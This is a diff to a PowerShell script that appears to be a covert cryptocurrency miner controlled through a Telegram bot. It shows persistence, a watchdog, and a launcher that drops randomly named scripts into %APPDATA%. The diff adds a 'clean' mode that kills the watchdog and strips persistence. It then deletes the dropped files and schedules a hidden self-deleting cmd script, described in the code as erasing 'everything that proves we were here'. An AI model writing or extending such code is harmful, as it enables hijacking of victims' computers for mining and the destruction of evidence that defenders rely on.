@@ -745,8 +745,10 @@ function Invoke-TelegramControl {
         Tg-Api 'sendMessage' @{ chat_id = $chat; text = ('bound to ' + $env:COMPUTERNAME + '; miner started') } | Out-Null
       }
       'uninstall' {
+        Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'UNINSTALLED - wiping all traces' } | Out-Null
         Stop-Miner; Remove-Persistence
-        Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'UNINSTALLED' } | Out-Null
+        Invoke-Clean
+        break
       }
       'threads' {
         $n = [int](($txt -split '\s+')[1])
@@ -1145,6 +1147,56 @@ function Invoke-Status {
   Write-Host ''
 }
 
+function Remove-TraceFiles {
+  # Erase everything that proves we were here. Runs AFTER the watchdog has been
+  # stopped, so nothing can respawn and re-create files mid-wipe. The running
+  # script itself is locked by Windows -> schedule the final delete via cmd.
+  try { Remove-Item $StopMark -Force -ErrorAction SilentlyContinue } catch {}
+  try { Remove-Item (Join-Path $Root 'run.dat') -Force -ErrorAction SilentlyContinue } catch {}
+  # the launcher drops us into %APPDATA%\Microsoft\<10 random chars>\<7 random>.ps1
+  try {
+    $parent = Split-Path $Root -Parent
+    foreach ($dd in @(Get-ChildItem -Path $parent -Directory -ErrorAction SilentlyContinue)) {
+      if ($dd.FullName -eq $Root) { continue }
+      if ($dd.Name.Length -eq 10 -and $dd.Name -match '^[A-Za-z]{10}$') {
+        foreach ($f in @(Get-ChildItem -Path $dd.FullName -Filter '*.ps1' -ErrorAction SilentlyContinue)) {
+          try { Remove-Item $f.FullName -Force } catch {}
+        }
+        try {
+          if (-not (Get-ChildItem -Path $dd.FullName -ErrorAction SilentlyContinue)) { Remove-Item $dd.FullName -Recurse -Force } catch {}
+        } catch {}
+      }
+    }
+  } catch {}
+  Log 'trace files removed'
+}
+
+function Invoke-Clean {
+  Log 'CLEAN MODE'
+  Stop-Miner
+  Remove-Persistence
+  Remove-WmiPersistence | Out-Null
+  try {
+    Get-CimInstance -ClassName Win32_Process -Filter "Name='powershell.exe'" -ErrorAction Stop |
+      Where-Object { $_.CommandLine -match 'watchdog' -and $_.CommandLine -match [regex]::Escape($AppName) } |
+      ForEach-Object { Stop-Process -Id $_.ProcessId -Force }
+  } catch {}
+  Start-Sleep -Seconds 1
+  Remove-TraceFiles
+  # delayed wipe: this script is still executing from $Root, so wait, then nuke
+  try {
+    $c = Join-Path $env:TEMP ('cj_cl_' + $AppName + '.cmd')
+    $b = '@echo off' + "`r`n" + 'ping -n 4 127.0.0.1 >nul' + "`r`n" +
+         'for %F in ("' + $Root + '\*") do del /f /q "%~F" 2>nul' + "`r`n" +
+         'for /d %D in ("' + $Root + '\*") do rd /s /q "%~D" 2>nul' + "`r`n" +
+         'rd /s /q "' + $Root + '" 2>nul' + "`r`n" +
+         'del /f /q "%~f0" >nul' + "`r`n"
+    Set-Content -Path $c -Value $b -Encoding ASCII
+    Start-Process -FilePath 'cmd.exe' -ArgumentList ('/c "' + $c + '"') -WindowStyle Hidden
+  } catch {}
+  Log 'clean scheduled'
+}
+
 function Invoke-Kill {
   Log 'KILL MODE'
   Remove-Item $StopMark -Force -ErrorAction SilentlyContinue
@@ -1156,6 +1208,7 @@ function Invoke-Kill {
       ForEach-Object { Stop-Process -Id $_.ProcessId -Force }
   } catch {}
   Start-Sleep -Seconds 1
+  Remove-TraceFiles
   if (-not [bool](_cfg 'keepFiles' $false)) {
     # running script is locked on Windows, so schedule the wipe AFTER we exit.
     # Otherwise leftover svc.log + data.json leave wallet/pool in plaintext.
